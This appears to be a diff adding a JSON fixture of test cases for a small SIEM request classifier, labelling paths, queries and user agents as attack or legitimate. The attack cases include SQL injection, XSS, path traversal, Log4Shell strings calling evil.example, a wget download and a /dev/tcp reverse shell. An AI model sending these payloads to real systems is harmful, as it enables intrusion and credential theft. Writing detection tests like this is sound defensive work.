@@ -1,0 +1,1298 @@
+{
+ "nota": "Casos compartidos del clasificador del micro-SIEM. Los usan los tests de cada lenguaje al que se porte. regla null = tráfico legítimo.",
+ "casos": [
+  {
+   "ruta": "/blog/wp-login.php",
+   "regla": "recon_cms.wordpress",
+   "bloquea": true
+  },
+  {
+   "ruta": "/2026/wp-login.php",
+   "regla": "recon_cms.wordpress",
+   "bloquea": true
+  },
+  {
+   "ruta": "/wp-includes/wlwmanifest.xml",
+   "regla": "recon_cms.wordpress",
+   "bloquea": true
+  },
+  {
+   "ruta": "/site/wp-includes/wlwmanifest.xml",
+   "regla": "recon_cms.wordpress",
+   "bloquea": true
+  },
+  {
+   "ruta": "//xmlrpc.php",
+   "consulta": "rsd",
+   "regla": "honeypot.exact",
+   "bloquea": true
+  },
+  {
+   "ruta": "/shop/wp-json/wp/v2/users",
+   "regla": "recon_cms.wordpress",
+   "bloquea": true
+  },
+  {
+   "ruta": "/cms/wp-content/plugins/x/readme.txt",
+   "regla": "recon_cms.wordpress",
+   "bloquea": true
+  },
+  {
+   "ruta": "/WP-ADMIN/setup-config.php",
+   "regla": "recon_cms.wordpress",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "consulta": "rest_route=%2Fwp%2Fv2%2Fusers&per_page=100",
+   "regla": "recon_cms.wordpress",
+   "bloquea": true
+  },
+  {
+   "ruta": "/phpmyadmin/index.php",
+   "regla": "recon_cms.panels",
+   "bloquea": true
+  },
+  {
+   "ruta": "/phpMyAdmin-5.2.1/",
+   "regla": "recon_cms.panels",
+   "bloquea": true
+  },
+  {
+   "ruta": "/adminer-4.8.1.php",
+   "regla": "recon_cms.panels",
+   "bloquea": true
+  },
+  {
+   "ruta": "/tools/phpmyadmin/",
+   "regla": "recon_cms.panels",
+   "bloquea": true
+  },
+  {
+   "ruta": "/pma/",
+   "regla": "recon_cms.panels",
+   "bloquea": true
+  },
+  {
+   "ruta": "/administrator/index.php",
+   "regla": "recon_cms.panels",
+   "bloquea": true
+  },
+  {
+   "ruta": "/vendor/phpunit/phpunit/src/Util/PHP/eval-stdin.php",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/lib/phpunit/Util/PHP/eval-stdin.php",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/_ignition/execute-solution",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/actuator/env",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/api/actuator/heapdump",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/telescope/requests",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/server-status",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/cgi-bin/luci/;stok=/locale",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/boaform/admin/formLogin",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/HNAP1/",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/solr/admin/info/system",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/nacos/v1/auth/users",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/geoserver/web/",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/dana-na/auth/url_default/welcome.cgi",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/remote/fgt_lang",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/owa/auth/logon.aspx",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/ecp/Current/exporttool/microsoft.exchange.ediscovery.exporttool.application",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/manager/html",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/v2/_catalog",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/containers/json",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/_cat/indices",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/phpinfo.php",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/php_info.php",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/shell.php",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/wso.php",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/c99.php",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.env",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.env.production",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/api/.env",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/laravel/.env.bak",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.git/HEAD",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/static../.git/config",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.svn/entries",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.DS_Store",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.vscode/sftp.json",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.docker/config.json",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.kube/config",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.aws/credentials",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.ssh/id_ed25519",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/id_rsa",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/certs/server.pem",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/server.key",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/private.key",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/credentials.json",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/secrets.yml",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/appsettings.Production.json",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/web.config",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/docker-compose.yml",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/terraform.tfstate",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/.htpasswd",
+   "regla": "secrets_probing.dotfiles",
+   "bloquea": true
+  },
+  {
+   "ruta": "/backup.sql",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/dump.sql.gz",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/db.sqlite",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/backup",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/backups/",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/backup/db.tar.gz",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/files/backup/db",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/backup-2026.zip",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/database.zip",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/site.tar.gz",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/www.rar",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/public_html.zip",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/index.php.bak",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/respaldo_2026.zip",
+   "regla": "secrets_probing.backups",
+   "bloquea": true
+  },
+  {
+   "ruta": "/files/%2e%2e%2f%2e%2e%2fetc/passwd",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/a/%252e%252e/config",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/x/..%5c..%5cwindows/win.ini",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/..;/manager/html",
+   "regla": "recon_cms.exploits",
+   "bloquea": true
+  },
+  {
+   "ruta": "/a%00.jpg",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "file=../../../../etc/passwd",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "file=....//....//etc/passwd",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "page=php://filter/convert.base64-encode/resource=index",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "url=file:///etc/shadow",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "f=%c0%ae%c0%ae/%c0%ae%c0%ae/etc",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "doc=..%2f.env",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "x=%&file=%2e%2e%2f%2e%2e%2fetc%2fpasswd",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "f=/proc/self/environ",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/descargar",
+   "consulta": "%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input",
+   "regla": "path_traversal",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1+UNION+SELECT+1,2,3--",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1/**/union/**/all/**/select/**/null,null",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1/*!50000union*//*!50000select*/1",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=-1 union select password from users",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=%27%20or%20%271%27%3D%271",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1' or 1=1--",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1 and 7=7",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1' AND SLEEP(5)-- -",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=if(now()=sysdate(),sleep(15),0)",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1;waitfor delay '0:0:5'--",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1 and extractvalue(1,concat(0x7e,version()))",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1'; drop table users--",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=1;select pg_sleep(5)",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=<script>alert(1)</script>",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=<svg/onload=alert(1)>",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=%22%20autofocus%20onfocus%3Dalert(1)%20x%3D%22",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "next=javascript:alert(document.cookie)",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "x=%&q=%3Cscript%3Ealert(1)%3C/script%3E",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=<body onpageshow=1 onload=alert(1)>",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "name={{7*7}}",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "name=${7*7}",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "name=<%= 7*7 %>",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "__proto__[admin]=1",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "a[constructor][prototype][x]=1",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "class.module.classLoader.resources.context.parent.pipeline.first.pattern=x",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "s=/index/%5Cthink%5Capp/invokefunction&function=call_user_func_array&vars[0]=system",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3d1",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "ip=127.0.0.1;wget http://evil.example/x.sh",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "ip=127.0.0.1|cat /etc/hostname",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "cmd=$(id)",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "cmd=`whoami`",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "h=1;bash -i >& /dev/tcp/1.2.3.4/9001",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "url=http://169.254.169.254/latest/meta-data/iam/",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "url=http://metadata.google.internal/computeMetadata/v1/",
+   "regla": "injection",
+   "bloquea": true
+  },
+  {
+   "ruta": "/r",
+   "consulta": "u=%0d%0aSet-Cookie:%20a=b",
+   "regla": "injection.cabeceras_crlf",
+   "bloquea": true
+  },
+  {
+   "ruta": "/r",
+   "consulta": "u=x%0D%0ALocation:%20https://evil.example",
+   "regla": "injection.cabeceras_crlf",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "consulta": "x=${jndi:ldap://evil.example/a}",
+   "regla": "injection.log4shell",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "${jndi:ldap://evil.example/a}",
+   "regla": "injection.log4shell",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "cabeceras": [
+    "${${lower:j}ndi:${lower:l}dap://evil.example/a}"
+   ],
+   "regla": "injection.log4shell",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "() { :; }; /bin/bash -c \"id\"",
+   "regla": "injection.log4shell",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "sqlmap/1.8#stable (https://sqlmap.org)",
+   "regla": "bad_bot.ua",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "Mozilla/5.00 (Nikto/2.5.0)",
+   "regla": "bad_bot.ua",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "Fuzz Faster U Fool v2.1.0",
+   "regla": "bad_bot.ua",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "Wfuzz/3.1.0",
+   "regla": "bad_bot.ua",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "gobuster/3.6",
+   "regla": "bad_bot.ua",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "Mozilla/5.0 zgrab/0.x",
+   "regla": "bad_bot.ua",
+   "bloquea": true
+  },
+  {
+   "ruta": "/",
+   "ua": "Mozilla/5.0 (compatible; Nmap Scripting Engine)",
+   "regla": "bad_bot.ua",
+   "bloquea": true
+  },
+  {
+   "metodo": "TRACE",
+   "ruta": "/",
+   "regla": "protocol_anomaly.method",
+   "bloquea": true
+  },
+  {
+   "metodo": "CONNECT",
+   "ruta": "/",
+   "regla": "protocol_anomaly.method",
+   "bloquea": true
+  },
+  {
+   "metodo": "TRACK",
+   "ruta": "/",
+   "regla": "protocol_anomaly.method",
+   "bloquea": true
+  },
+  {
+   "ruta": "/index.php",
+   "regla": "recon_cms.otra_tecnologia",
+   "bloquea": false
+  },
+  {
+   "ruta": "/contacto.php",
+   "regla": "recon_cms.otra_tecnologia",
+   "bloquea": false
+  },
+  {
+   "ruta": "/old/pagina.asp",
+   "regla": "recon_cms.otra_tecnologia",
+   "bloquea": false
+  },
+  {
+   "ruta": "/index.jsp",
+   "regla": "recon_cms.otra_tecnologia",
+   "bloquea": false
+  },
+  {
+   "ruta": "/default.aspx",
+   "regla": "recon_cms.otra_tecnologia",
+   "bloquea": false
+  },
+  {
+   "ruta": "/descargas/kit.zip",
+   "regla": "secrets_probing.archivos",
+   "bloquea": false
+  },
+  {
+   "ruta": "/archivos/manual-2026.rar",
+   "regla": "secrets_probing.archivos",
+   "bloquea": false
+  },
+  {
+   "ruta": "/config.json",
+   "regla": "secrets_probing.archivos",
+   "bloquea": false
+  },
+  {
+   "ruta": "/media/webinar.zip",
+   "regla": "secrets_probing.archivos",
+   "bloquea": false
+  },
+  {
+   "ruta": "/kit-web.zip",
+   "regla": "secrets_probing.archivos",
+   "bloquea": false
+  },
+  {
+   "ruta": "/",
+   "consulta": "author=3",
+   "regla": "recon_cms.autores",
+   "bloquea": false
+  },
+  {
+   "ruta": "/graphql",
+   "consulta": "query={__schema{types{name}}}",
+   "regla": "recon_cms.graphql",
+   "bloquea": false
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=%22rock%22+or+%22jazz%22",
+   "regla": "injection.posible",
+   "bloquea": false
+  },
+  {
+   "ruta": "/",
+   "ua": "Mozilla/5.0 (compatible; CensysInspect/1.1; +https://about.censys.io/)",
+   "regla": "bad_bot.medicion",
+   "bloquea": false
+  },
+  {
+   "metodo": "PROPFIND",
+   "ruta": "/",
+   "regla": "protocol_anomaly.webdav",
+   "bloquea": false
+  },
+  {
+   "ruta": "/docs/backup",
+   "regla": null,
+   "porque": "documentación sobre copias"
+  },
+  {
+   "ruta": "/notas/backup-3-2-1",
+   "regla": null,
+   "porque": "artículo"
+  },
+  {
+   "ruta": "/en/blog/backup/restaurar",
+   "regla": null,
+   "porque": "artículo en subcarpeta"
+  },
+  {
+   "ruta": "/servicios/backup/",
+   "regla": null,
+   "porque": "servicio de respaldo"
+  },
+  {
+   "ruta": "/pma-colombia",
+   "regla": null,
+   "porque": "empieza igual que phpMyAdmin"
+  },
+  {
+   "ruta": "/drupal-a-astro",
+   "regla": null,
+   "porque": "servicio de migración"
+  },
+  {
+   "ruta": "/joomla-vs-astro",
+   "regla": null,
+   "porque": "artículo"
+  },
+  {
+   "ruta": "/telescopios",
+   "regla": null,
+   "porque": "empieza igual que telescope"
+  },
+  {
+   "ruta": "/productos/solrac",
+   "regla": null,
+   "porque": "contiene solr"
+  },
+  {
+   "ruta": "/.well-known/security.txt",
+   "regla": null,
+   "porque": "estándar"
+  },
+  {
+   "ruta": "/.well-known/acme-challenge/abc",
+   "regla": null,
+   "porque": "certificados"
+  },
+  {
+   "ruta": "/.well-known/assetlinks.json",
+   "regla": null,
+   "porque": "app de Android"
+  },
+  {
+   "ruta": "/robots.txt",
+   "regla": null,
+   "porque": "rastreadores"
+  },
+  {
+   "ruta": "/sitemap.xml",
+   "regla": null,
+   "porque": "rastreadores"
+  },
+  {
+   "ruta": "/favicon.ico",
+   "regla": null,
+   "porque": "navegador"
+  },
+  {
+   "ruta": "/apple-touch-icon.png",
+   "regla": null,
+   "porque": "navegador"
+  },
+  {
+   "ruta": "/manifest.webmanifest",
+   "regla": null,
+   "porque": "PWA"
+  },
+  {
+   "ruta": "/api/environment",
+   "regla": null,
+   "porque": "contiene env"
+  },
+  {
+   "ruta": "/environments/prod",
+   "regla": null,
+   "porque": "contiene env"
+  },
+  {
+   "ruta": "/gitlab",
+   "regla": null,
+   "porque": "empieza igual que .git"
+  },
+  {
+   "ruta": "/en/notes/union-select-explicado",
+   "regla": null,
+   "porque": "artículo sobre inyección"
+  },
+  {
+   "ruta": "/producto/llave-pem-32mm",
+   "regla": null,
+   "porque": "contiene pem"
+  },
+  {
+   "ruta": "/categor%C3%ADa/ni%C3%B1os",
+   "regla": null,
+   "porque": "tildes"
+  },
+  {
+   "ruta": "/b%C3%BAsqueda/100%25-algod%C3%B3n",
+   "regla": null,
+   "porque": "porcentaje literal"
+  },
+  {
+   "ruta": "/archivos/contrato.pdf",
+   "regla": null,
+   "porque": "descarga"
+  },
+  {
+   "ruta": "/img/foto.old-town.jpg",
+   "regla": null,
+   "porque": "contiene old"
+  },
+  {
+   "ruta": "/api/v1/tokens",
+   "regla": null,
+   "porque": "no es el señuelo"
+  },
+  {
+   "ruta": "/reset-password",
+   "regla": null,
+   "porque": "cuenta"
+  },
+  {
+   "ruta": "/admin/backups",
+   "regla": null,
+   "porque": "panel propio de copias"
+  },
+  {
+   "ruta": "/cgi",
+   "regla": null,
+   "porque": "no es cgi-bin"
+  },
+  {
+   "ruta": "/manager",
+   "regla": null,
+   "porque": "panel propio"
+  },
+  {
+   "ruta": "/shells",
+   "regla": null,
+   "porque": "producto"
+  },
+  {
+   "ruta": "/que-paso..",
+   "regla": null,
+   "porque": "puntos suspensivos"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "sort=recent&page=2",
+   "regla": null,
+   "porque": "orden"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=credit+union+select+committee",
+   "regla": null,
+   "porque": "frase en inglés"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=javascript%3A+guia+completa",
+   "regla": null,
+   "porque": "búsqueda técnica"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=O%27Neill",
+   "regla": null,
+   "porque": "apellido"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=it%27s+or+isn%27t",
+   "regla": null,
+   "porque": "inglés"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=this+or+that",
+   "regla": null,
+   "porque": "inglés"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=rock+and+roll",
+   "regla": null,
+   "porque": "inglés"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=time.sleep(5)+en+python",
+   "regla": null,
+   "porque": "búsqueda técnica"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=como+usar+/bin/bash",
+   "regla": null,
+   "porque": "búsqueda técnica"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=169.254.169.254",
+   "regla": null,
+   "porque": "búsqueda técnica sin URL"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=C%2B%2B",
+   "regla": null,
+   "porque": "lenguaje"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=100%25+algodon",
+   "regla": null,
+   "porque": "porcentaje"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "descuento=50%",
+   "regla": null,
+   "porque": "porcentaje mal codificado"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "texto=Hola%20Mike%2C%0Aquiero%20una%20p%C3%A1gina%0ALocation%3A%20Bogot%C3%A1",
+   "regla": null,
+   "porque": "mensaje prellenado con saltos"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "volver=../catalogo",
+   "regla": null,
+   "porque": "enlace relativo"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "callbackUrl=https%3A%2F%2Fcodebymike.net%2Fadmin",
+   "regla": null,
+   "porque": "vuelta del login"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "code=abc123&state=eyJhbGciOiJIUzI1NiJ9.e30.x%3D%3D",
+   "regla": null,
+   "porque": "OAuth"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "id=117-1698-22&env=test",
+   "regla": null,
+   "porque": "retorno de la pasarela"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "utm_source=wa&utm_campaign=fin%20de%20a%C3%B1o",
+   "regla": null,
+   "porque": "campaña"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "fbclid=IwAR3or1-and_select",
+   "regla": null,
+   "porque": "identificador de Facebook"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "a=1;b=2",
+   "regla": null,
+   "porque": "separador antiguo"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "filtro[precio][gte]=1000",
+   "regla": null,
+   "porque": "filtro anidado"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=select+a+union+rep",
+   "regla": null,
+   "porque": "inglés"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "precio=10*2",
+   "regla": null,
+   "porque": "cálculo"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=%7B%7B+nombre+%7D%7D",
+   "regla": null,
+   "porque": "plantilla sin operación"
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=online%20%3D%20presencial",
+   "regla": null,
+   "porque": "contiene on y ="
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "q=%27online%20%3D%20si",
+   "regla": null,
+   "porque": "comilla delante de online="
+  },
+  {
+   "ruta": "/buscar",
+   "consulta": "data=Zm9v+or+YmFy==",
+   "regla": null,
+   "porque": "base64 con espacios"
+  },
+  {
+   "ruta": "/",
+   "ua": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36",
+   "regla": null,
+   "porque": "Chrome"
+  },
+  {
+   "ruta": "/",
+   "ua": "Mozilla/5.0 (compatible; Googlebot/2.1; +http://www.google.com/bot.html)",
+   "regla": null,
+   "porque": "Google"
+  },
+  {
+   "ruta": "/",
+   "ua": "facebookexternalhit/1.1",
+   "regla": null,
+   "porque": "vista previa"
+  },
+  {
+   "ruta": "/",
+   "ua": "WhatsApp/2.24",
+   "regla": null,
+   "porque": "vista previa"
+  },
+  {
+   "ruta": "/",
+   "ua": "python-requests/2.32",
+   "regla": null,
+   "porque": "integración propia"
+  },
+  {
+   "ruta": "/",
+   "ua": "curl/8.5.0",
+   "regla": null,
+   "porque": "integración propia"
+  },
+  {
+   "ruta": "/",
+   "ua": "GPTBot/1.2",
+   "regla": null,
+   "porque": "agente de IA"
+  },
+  {
+   "ruta": "/",
+   "ua": "okhttp/4.12.0",
+   "regla": null,
+   "porque": "app móvil"
+  },
+  {
+   "ruta": "/",
+   "ua": "",
+   "regla": null,
+   "porque": "sin User-Agent"
+  },
+  {
+   "metodo": "GET",
+   "ruta": "/api/pedidos",
+   "regla": null,
+   "porque": "método normal"
+  },
+  {
+   "metodo": "HEAD",
+   "ruta": "/api/pedidos",
+   "regla": null,
+   "porque": "método normal"
+  },
+  {
+   "metodo": "POST",
+   "ruta": "/api/pedidos",
+   "regla": null,
+   "porque": "método normal"
+  },
+  {
+   "metodo": "PUT",
+   "ruta": "/api/pedidos",
+   "regla": null,
+   "porque": "método normal"
+  },
+  {
+   "metodo": "PATCH",
+   "ruta": "/api/pedidos",
+   "regla": null,
+   "porque": "método normal"
+  },
+  {
+   "metodo": "DELETE",
+   "ruta": "/api/pedidos",
+   "regla": null,
+   "porque": "método normal"
+  },
+  {
+   "metodo": "OPTIONS",
+   "ruta": "/api/pedidos",
+   "regla": null,
+   "porque": "método normal"
+  }
+ ]
+}
